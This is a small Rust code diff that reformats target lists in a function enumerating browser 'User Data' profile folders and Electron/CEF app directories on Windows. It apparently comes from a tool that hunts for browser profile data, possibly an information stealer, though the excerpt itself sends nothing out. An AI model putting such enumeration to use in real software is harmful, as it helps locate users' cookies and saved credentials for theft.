@@ -90,8 +90,12 @@ pub fn targets(id: &str) -> Vec<Target> {
         }
         "browser" => {
             for b in [
-                r"Google\Chrome\User Data", r"Microsoft\Edge\User Data", r"CocCoc\Browser\User Data",
-                r"BraveSoftware\Brave-Browser\User Data", r"Vivaldi\User Data", r"Chromium\User Data",
+                r"Google\Chrome\User Data",
+                r"Microsoft\Edge\User Data",
+                r"CocCoc\Browser\User Data",
+                r"BraveSoftware\Brave-Browser\User Data",
+                r"Vivaldi\User Data",
+                r"Chromium\User Data",
                 r"Yandex\YandexBrowser\User Data",
             ] {
                 let base = format!(r"{local}\{b}");
@@ -115,7 +119,19 @@ pub fn targets(id: &str) -> Vec<Target> {
         }
         "apps" => {
             // Any Electron or CEF program gives itself away by its folder layout.
-            let browsers = ["google", "microsoft", "coccoc", "bravesoftware", "vivaldi", "chromium", "yandex", "opera software", "mozilla", "packages", "temp"];
+            let browsers = [
+                "google",
+                "microsoft",
+                "coccoc",
+                "bravesoftware",
+                "vivaldi",
+                "chromium",
+                "yandex",
+                "opera software",
+                "mozilla",
+                "packages",
+                "temp",
+            ];
             for base in [&roaming, &local] {
                 for a in subdirs(base) {
                     if browsers.contains(&a.to_lowercase().as_str()) {
